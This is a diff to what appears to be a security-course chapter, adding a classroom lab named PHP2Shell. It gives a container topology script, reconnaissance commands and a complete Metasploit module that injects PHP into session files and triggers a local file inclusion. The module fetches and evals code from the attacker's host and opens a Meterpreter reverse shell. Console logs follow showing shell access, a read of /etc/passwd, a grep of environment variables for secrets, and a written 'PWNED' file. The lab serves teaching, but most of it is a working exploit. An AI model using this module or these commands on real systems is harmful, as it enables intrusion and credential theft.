@@ -1,4 +1,4 @@
-**<a name="exploitation-and-post-exploitation"></a>
+<a name="exploitation-and-post-exploitation"></a>
 # Exploitation and Post Exploitation
 
 
@@ -13,7 +13,7 @@ msfconsole is probably the most popular interface for the Metasploit Framework (
 <a name="sshole"></a>
 ## SSHole
 
-* **Note:** This vulnerability was prepared during my class by my students, [Ivyson Lucas](https://github.com/ivysonnn) and Geraldo Lucas.
+* **Note:** This vulnerability was prepared during my class by my students, [Ivyson Lucas](https://github.com/ivysonnn) and [Geraldo Lucas](https://github.com/gllucass).
 
  
 SSHole (CVE-2026-123158) is a critical authentication bypass vulnerability
@@ -245,10 +245,7 @@ Copy the script above, create a file as `sshhole.rb`, and paste it inside.
 
 ```
 chuck# nano sshhole.rb
-
 chuck# cp sshhole.rb opt/metasploit-framework/embedded/framework/modules/exploits/linux/ssh/
-
-
 ```
 
 Then, we start msfconsole and configure the exploit:
@@ -268,6 +265,328 @@ The CMD option accepts any Linux command you would like to run.
 
 Keep in mind that once Chuck authenticates, his working directory is /home/alice, so consider this path when running different commands.
 
+
+<a name="php2shell"></a>
+## PHP2Shell
+
+* **Note:** This vulnerability was prepared during my class by my students, [Kauã do Vale](https://github.com/DevlTz) and Yasmin Giordano Santos.
+
+PHP is one of the most widely used server-side scripting languages on the web, powering a large share of dynamic web applications in production. The vulnerability tracked as CVE-2026-109618, dubbed PHP2Shell, is officially described as an Out-of-Memory (OOM) corruption flaw in the Zend Engine, affecting PHP versions prior to 8.2.35 as well as end-of-life branches (7.x and 8.1).
+
+This documents the exploitation of Chain A associated with this mechanism: a Session File Injection technique combined with Local File Inclusion (LFI), publicly documented by Qi Deng. The objective is to demonstrate how combining the session.upload_progress mechanism with an unsanitized file inclusion parameter enables unauthenticated Remote Code Execution (RCE).
+
+In the proposed scenario, Chuck (the attacker) uses a custom Metasploit Framework module adapted from a public Proof of Concept (PoC) to inject a payload into a PHP session file and subsequently trigger its inclusion via the LFI vulnerability in the application hosted by Alice (the target).
+
+In this exercise, Metasploit will be used to gain access to Alice's shell by exploring SSHole.
+
+```python
+#!/usr/bin/python
+
+import os
+from containernet.net import Containernet
+from containernet.cli import CLI
+from containernet.term import makeTerm
+from mininet.log import info, setLogLevel
+
+def topology():
+    "Create a network."
+    DISPLAY_ID = 0
+    net = Containernet(ipBase='10.200.0.0/24')
+
+    os.system('sudo xhost +local:docker')
+    os.system('export DISPLAY=:{}'.format(DISPLAY_ID))
+
+    info("*** Creating nodes\n")
+    s1 = net.addSwitch('s1', failMode="standalone")
+    alice1 = net.addDocker('alice', dimage="ramonfontes/php2shell", cpu_shares=20,
+                           volumes=['/tmp/.X11-unix:/tmp/.X11-unix:rw'],
+                           environment={'DISPLAY':":{}".format(DISPLAY_ID)}, 
+                           mac='00:00:00:00:00:01')
+    chuck1 = net.addDocker('chuck', dimage="ramonfontes/seguranca", cpu_shares=20,
+                         volumes=['/tmp/.X11-unix:/tmp/.X11-unix:rw'],
+                         environment={'DISPLAY':":{}".format(DISPLAY_ID)}, 
+                         mac='00:00:00:00:00:02')
+
+    info("*** Creating Links\n")
+    net.addLink(s1, alice1)
+    net.addLink(s1, chuck1)
+
+    info("*** Starting network\n")
+    net.build()
+    s1.start([])
+
+    alice1.cmd("echo '10.200.0.1 alice' >> /etc/hosts")
+    alice1.cmd("service apache2 start")
+    makeTerm(chuck1, cmd="bash")
+
+    info("*** Running CLI\n")
+    CLI(net)
+
+    info("*** Stopping network\n")
+    net.stop()
+
+
+if __name__ == '__main__':
+    setLogLevel('info')
+    topology()
+```
+
+Once the script above is executed, the topology will be active and a terminal for the chuck node will open automatically.
+
+From Chuck's terminal, the first step is to identify which services are running on Alice. We will use Nmap to perform a service version scan:
+
+```
+chuck# nmap -sV 10.200.0.1
+
+Starting Nmap 7.95 ( https://nmap.org )
+Nmap scan report for alice (10.200.0.1)
+Host is up (0.00022s latency).
+Not shown: 999 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+80/tcp open  http    Apache httpd 2.4.62 ((Debian))
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 7.42 seconds
+```
+
+Nmap confirmed an Apache 2.4.62 server listening on port 80. However, it does not natively expose the PHP version. To retrieve this information, we can inspect the application's HTTP headers:
+
+```
+chuck# curl -sI http://10.200.0.1/
+
+HTTP/1.1 200 OK
+Date: Thu, 19 Nov 2026 00:54:01 GMT
+Server: Apache/2.4.62 (Debian)
+X-Powered-By: PHP/8.2.34
+Set-Cookie: PHPSESSID=0be4809859767f3477469e57281bcc20; path=/
+Expires: Thu, 19 Nov 1981 08:52:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate
+Pragma: no-cache
+Content-Type: text/html; charset=UTF-8
+```
+
+This confirms that an HTTP service is running on port 80 with Apache 2.4.62 and PHP 8.2.34—the attack vector used in this lab—showing that the target is vulnerable to CVE-2026-109618.
+
+
+```ruby
+class MetasploitModule < Msf::Exploit::Remote
+  Rank = ExcellentRanking
+
+  include Msf::Exploit::Remote::HttpClient
+  include Msf::Exploit::Remote::HttpServer::HTML
+
+  def initialize(info = {})
+    super(update_info(info,
+      'Name'           => 'PHP2Shell CVE-2026-109618 Chain A (Session Injection + LFI)',
+      'Description'    => %q{
+        This module exploits a pre-auth RCE in PHP (CVE-2026-109618) by injecting
+        PHP code into a session file via the session.upload_progress mechanism
+        and then including it through a Local File Inclusion (LFI) vulnerability.
+        Based on the Chain A PoC by Qi Deng (ikow).
+      },
+      'Author'         => [ 'Kauã do Vale', 'Yasmin Giordano', 'Qi Deng (ikow)' ],
+      'License'        => MSF_LICENSE,
+      'References'     =>
+        [
+          [ 'CVE', '2026-109618' ],
+          [ 'URL', 'https://github.com/ikow/php2shell-poc' ]
+        ],
+      'Platform'       => 'php',
+      'Arch'           => ARCH_PHP,
+      'Targets'        => [ [ 'Universal PHP', {} ] ],
+      'DefaultTarget'  => 0,
+      'DisclosureDate' => '2026-10-21',
+      'Notes'          => { 'Stability' => [ CRASH_SAFE ], 'SideEffects' => [ IOC_IN_LOGS ] },
+
+# --- Payload stageless e extensão stdapi ---
+      'DefaultOptions' => {
+        'PAYLOAD'    => 'php/meterpreter_reverse_tcp', # Stageless (sem a barra após meterpreter)
+        'EXTENSIONS' => 'stdapi'                       # Força o carregamento da extensão básica
+      }
+    ))
+
+    register_options(
+      [
+        OptString.new('TARGETURI', [true, 'The base path to the PHP application', '/']),
+        OptString.new('INJECT_PATH', [true, 'The endpoint that accepts file uploads', '/index.php']),
+        OptString.new('LFI_PATH', [true, 'The endpoint vulnerable to LFI', '/index.php']),
+        OptString.new('LFI_PARAM', [true, 'The parameter name used for LFI', 'page']),
+        OptString.new('SESSION_PATH', [true, 'Server path to session files', '/var/lib/php/sessions']),
+        OptInt.new('ATTEMPTS', [true, 'Number of exploitation attempts', 1])
+      ])
+  end
+
+  def check
+    res = send_request_cgi({ 'method' => 'GET', 'uri' => normalize_uri(target_uri.path, datastore['INJECT_PATH']) })
+    return CheckCode::Detected if res && res.code == 200
+    CheckCode::Safe
+  end
+
+  def on_request_uri(cli, request)
+    if request.uri.ends_with?('.php')
+      # Embala o payload para garantir execução via eval no alvo
+      send_response(cli, "<?php #{payload.encoded} ?>", { 'Content-Type' => 'text/plain' })
+    else
+      send_not_found(cli)
+    end
+  end
+
+  def exploit
+    start_service({'Uri' => { 'Path' => '/' }})
+    print_status("HTTP server started on #{datastore['SRVHOST']}:#{datastore['SRVPORT']}")
+
+    payload_url = "http://#{datastore['LHOST']}:#{datastore['SRVPORT']}/payload.php"
+
+    datastore['ATTEMPTS'].times do |attempt|
+      print_status("Attempt #{attempt + 1} of #{datastore['ATTEMPTS']}")
+      sid = "exploit" + Rex::Text.rand_text_alphanumeric(20)
+      session_file = "#{datastore['SESSION_PATH']}/sess_#{sid}"
+
+      php_code = "<?php $c=file_get_contents('#{payload_url}'); eval('?>'.$c); ?>"
+      print_status("Injecting payload URL: #{payload_url}")
+
+      boundary = "----WebKitFormBoundary" + Rex::Text.rand_text_alphanumeric(16)
+      body = ""
+      body << "--#{boundary}\r\n"
+      body << "Content-Disposition: form-data; name=\"PHPSESSID\"\r\n\r\n#{sid}\r\n"
+      body << "--#{boundary}\r\n"
+      body << "Content-Disposition: form-data; name=\"PHP_SESSION_UPLOAD_PROGRESS\"\r\n\r\nx\r\n"
+      body << "--#{boundary}\r\n"
+      body << "Content-Disposition: form-data; name=\"f\"; filename=\"#{php_code}\"\r\n\r\nZ\r\n"
+      body << "--#{boundary}--\r\n"
+
+      send_request_cgi({
+        'method' => 'POST', 'uri' => normalize_uri(target_uri.path, datastore['INJECT_PATH']),
+        'ctype' => "multipart/form-data; boundary=#{boundary}", 'data' => body, 'cookie' => "PHPSESSID=#{sid}"
+      })
+
+      sleep(0.5)
+
+      lfi_uri = normalize_uri(target_uri.path, datastore['LFI_PATH'])
+      print_status("Triggering LFI: #{session_file}")
+
+      res_lfi = send_request_cgi({
+        'method' => 'GET', 'uri' => lfi_uri,
+        'vars_get' => { datastore['LFI_PARAM'] => session_file }, 'cookie' => "PHPSESSID=#{sid}"
+      })
+
+      # --- Verifica se a sessão está REALMENTE ativa e interativa ---
+      sleep(1) # Dá 1 segundo para o Meterpreter negociar a conexão
+      if framework.sessions.values.any? { |s| s.respond_to?(:interactive) && s.interactive? }
+        print_good("Sessão Meterpreter ativa estabelecida com sucesso!")
+        break
+      elsif res_lfi && res_lfi.code == 200
+        print_warning("LFI retornou 200, mas a sessão ainda não está ativa. Tentando novamente...")
+      end
+    end
+  end
+end                           
+```
+
+Copy the script above, create a file as `php2shell_chain_a_session_lfi.rb`, and paste it inside.
+
+```
+chuck# nano php2shell_chain_a_session_lfi.rb
+chuck# cp php2shell_chain_a_session_lfi.rb opt/metasploit-framework/embedded/framework/modules/exploits/multi/http/
+```
+
+
+The `exploit/multi/http/php2shell_chain_a_session_lfi` module directly exploits an LFI vulnerability in `index.php` by leveraging the `session.upload_progress` mechanism to inject a PHP payload into a session file, subsequently forcing its inclusion via the vulnerable `page` parameter. The `php/meterpreter_reverse_tcp` (stageless) payload is automatically configured by the module, with the `stdapi` extension loaded to ensure session stability. 
+
+In Chuck's terminal, start Metasploit in quiet mode and configure the exploit::
+
+```
+chuck# msfconsole -q
+
+msf6 > use exploit/multi/http/php2shell_chain_a_session_lfi
+msf6 exploit(multi/http/php2shell_chain_a_session_lfi) > set RHOSTS 10.200.0.1
+msf6 exploit(multi/http/php2shell_chain_a_session_lfi) > set LHOST 10.200.0.2
+msf6 exploit(multi/http/php2shell_chain_a_session_lfi) > set SRVHOST 10.200.0.2
+msf6 exploit(multi/http/php2shell_chain_a_session_lfi) > set SRVPORT 8080
+msf6 exploit(multi/http/php2shell_chain_a_session_lfi) > run
+
+
+[*] Exploit running as background job 0.
+[*] Exploit completed, but no session was created.
+
+[*] Started reverse TCP handler on 10.200.0.2:4444
+[*] Using URL: http://10.200.0.2:8080/
+[*] HTTP server started on 0.0.0.0:8080
+[*] Attempt 1 of 1
+[*] Injecting payload URL: http://10.200.0.2:8080/payload.php
+[*] Triggering LFI: /var/lib/php/sessions/sess_exploittwIkyPirXoanU7KRKBGlf
+[*] Meterpreter session 1 opened (10.200.0.2:4444 -> 10.200.0.1:55052) at 2026-11-19 00:20:05 +0000
+[*] Server stopped.
+```
+
+The sequence of logs demonstrates that the TCP handler was started, the payload was injected into the target's session file, the LFI was triggered, and the Meterpreter session was successfully established.
+
+Right now, interact with the open Meterpreter session to validate the access obtained and the characteristics of the compromised environment:
+
+```
+msf6 exploit(multi/http/php2shell_chain_a_session_lfi) > sessions -i 1
+[*] Starting interaction with 1...
+
+meterpreter > getuid
+Server username: www-data
+
+meterpreter > sysinfo
+Computer        : alice
+OS              : Linux alice 6.11.0-17-generic #17~24.04.2-Ubuntu SMP PREEMPT_DYNAMIC x86_64
+Architecture    : x64
+Meterpreter     : php/linux
+```
+
+From an interactive shell within the session, perform the following checks:
+
+```
+meterpreter > shell
+Process 71 created.
+Channel 0 created.
+```
+
+1. Reading of sensitive system files:
+
+```
+cat /etc/passwd
+
+root:x:0:0:root:/root:/bin/bash
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+```
+
+2. Exfiltration of the application source code (confirming access to the webroot):
+
+```
+head -n 5 /var/www/html/index.php
+
+<?php
+session_start();
+$page = isset($_GET['page']) ? $_GET['page'] : 'home';
+$content = "";
+```
+
+3. Searching for credentials in environment variables:
+
+``` 
+env | grep -i -E "pass|secret|key"
+
+(Sem retorno - ambiente sem credenciais expostas neste laboratório; técnica válida em ambientes reais)
+```
+
+4. Checking write capability on the file system:
+
+```
+echo "PWNED by Kauã e Yasmin - CVE-2026-109618" > /tmp/pwned.txt
+cat /tmp/pwned.txt
+
+PWNED by Kauã e Yasmin - CVE-2026-109618
+```
+
+5. Exit the shell and return to Meterpreter:
+
+```
+exit
+```
 
 <a name="backdoors"></a>
 ## Backdoors
